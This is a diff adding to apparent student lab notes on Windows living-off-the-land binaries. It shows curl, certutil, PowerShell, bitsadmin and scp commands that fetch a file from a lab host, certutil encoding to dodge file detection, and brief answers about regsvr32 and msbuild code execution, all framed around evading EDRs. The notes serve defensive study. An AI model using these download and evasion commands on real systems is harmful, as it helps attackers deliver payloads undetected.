@@ -84,3 +84,56 @@ The Windows Management Instrumentation Command-line (or `wmic`) is the console p
 2. Many of these binaries would be suspicious to a defender, but I think the one I'd be most worried about is `netsh`. Even in a list of commands like `net localgroup administrators`, `netsh` stands out by not only being somewhat niche, but I can't think of many people who would use it other than hackers. `net` has the chance of being found in a Reddit comments section, but `netsh` feels much more obscure.
 3. An attacker might use `wmic` instead of PowerShell to avoid detection through PowerShell logs. PowerShell has extensive documentation and logging, so many EDRs, defenders, and forensics analysts will check it first (or early) into a search. `wmic` is also a LOLBin, so it can be used by other processes and applications in a legitimate setting.
 # Execution, Download, and Defense Evasion LOLBin Execution
+### `curl` - \[T1105] Ingress Tool Transfer
+```
+curl 10.0.17.45:8000/scaryLookingFile.txt -o C:\Temp\scaryLookingFile.txt
+```
+![[{2D170181-E070-485C-9FD7-504FBACEE50A}.png]]
+
+`curl` is the cross-platform default method for downloading a file. It's able to download any file from any URL, and then write the file to anywhere that the user can access. In the screenshot above, the command is `curl`, the location of the file to download, and then `-o` directing the utility to save the file to a specific directory. This avoids downloading a file using a web browser directly, and is a fairly recent addition to Windows, so it may be ignored by EDRs.
+### `certutil` - \[T1105] Ingress Tool Transfer
+```
+certutil.exe -urlcache -f http://10.0.17.45:8000/scaryLookingFile.txt C:\Temp\certScaryLookingFile.txt
+```
+![[{DE0E058C-461F-4BC3-8325-E0AC0405CBE4}.png]]
+
+`certutil` is the Windows utility for downloading, encoding, and decoding certificate files. It can be used to download any file, as seen above. `-urlcache` causes the utility to display or delete URL cache entries. `-f` causes it to force overwrite, adding a path. The parameters after that are the URL to download from, and the path to save the file to. This appears to be a little-known method of downloading a file, so it might not be recognized by detection rules or EDRs.
+### `powershell` - \[T1105] Ingress Tool Transfer
+```
+poewrshell -C "IWR http://10.0.17.45:8000/scaryLookingFile.txt -O C:\Temp\psScaryLookingFile.txt"
+```
+![[{4F2A571F-DDCF-406B-BB44-E803D2D2D227}.png]]
+
+PowerShell is a scripting utility for Windows. It contains utilities like `Invoke-WebRequest` (AKA `IWR`) that can download files to any path that the user can write to on the drive. `powershell -C` allows the user to run a PowerShell command without spawning a new command prompt or saving the command to the PowerShell log files. The `"IWR ... -O ..."` portion runs `Invoke-WebRequest` with the URL and the output path as parameters.
+### `certutil` - \[T1027.013] Encrypted/Encoded File
+```
+certutil -encode C:\Temp\certScaryLookingFile.txt C:\Temp\certScaryLookingFile.txt64
+certutil -decode C:\Temp\certScaryLookingFile.txt64 C:\Temp\certScaryLookingFile.txt64dec
+```
+![[{A5F31D6E-3381-4036-B30A-EF798D254C65}.png]]
+![[{C0D9A264-5851-4A53-BC2A-F312E791F8F8}.png]]
+
+Along with downloading files, `certutil` can be used to encode and decode files to and from Base64. `certutil -decode` or `-encode` are used to direct the utility to encode or decode the file. The following two parameters are the paths to the input and output files. This can be used to avoid file detection or ease of viewing after it's been downloaded.
+
+### `bitsadmin` - \[T1105] Ingress Tool Transfer
+```
+bitsadmin /create 1
+bitsadmin /addfile 1 http://10.0.17.45:8000/scaryLookingFile.txt C:\Temp\bitsScaryLookingFile.txt
+bitsadmin /resume 1
+bitsadmin /complete 1
+```
+![[{120D6FDD-114A-4B38-BA1E-7F0A1B842AF7}.png]]
+![[{F8BBF85F-23EF-4673-B33F-9EBBC01B652E}.png]]
+
+`bitsadmin` is the command-line tool for creating and monitoring Background Intelligent Transfer Service jobs. Background Intelligent Transfer Service is the service used by Windows to download Windows Updates, so it's likely completely ignored by EDRs. Above, the first command creates a job, the second provides it with the input URL and output path, the third starts the job, and the last marks the job as completed.
+### `scp` - \[T1105] Ingress Tool Transfer
+```
+scp champuser@10.0.17.45:/home/champuser/scaryLookingFile.txt C:\Temp\scpScaryLookingFile.txt
+```
+![[{62034212-2C79-4667-BF55-337F33FF48BE}.png]]
+
+`scp` is the command-line utility for Secure Copy Protocol. It allows someone to download a file from another host using an SSH connection. This is also a somewhat recent addition to Windows, so it may not be detected by firewalls and EDRs: additionally, the file is being encrypted in transit, so a firewall wouldn't be able to view the file anyway.
+## Questions to answer
+1. `scp`, `bitsadmin`, and `certutil` can download a file without triggering most firewall alerts, as they likely aren't accounted for in hardening.
+2. `regsvr32` can execute code without writing it to the disk by executing a remote `.sct` script file using the `/i` option.
+3. `msbuild` can be used to run inline tasks. Inline tasks can be used to compile and run C# or Visual Basic code in a command line, without much oversight form the OS. This shows a deeper problem; the presence of any compiler on a device allows you to compile and run executables locally on that device.
